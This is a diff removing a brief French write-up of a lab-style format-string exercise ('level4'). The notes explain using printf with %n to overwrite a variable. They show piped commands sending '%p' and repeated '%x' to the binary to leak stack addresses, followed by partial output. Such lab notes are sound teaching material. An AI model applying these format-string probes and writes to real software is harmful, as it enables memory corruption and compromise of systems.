@@ -1,7 +1,0 @@
-Meme logique que l'ex 03. Il faut utiliser le printf et %n pour ecrire une valeur 
-dans une variable. 
-Il faut deja l'adresse de cette variable 'm'. On utilise donc (python -c "print '%p'") | ./level4 pour l'afficher. 
-On a : 0xb7ff26b0
-On regarde ou elle est dans la stack et on a : 
-(python -c "print 'AAAA ' + '%x ' * 20") | ./level4
-AAAA b7ff26b0 bffff784 b7fd0ff4 0 0 bffff748 804848d bffff540 200 b7fd1ac0 b7ff37d0...
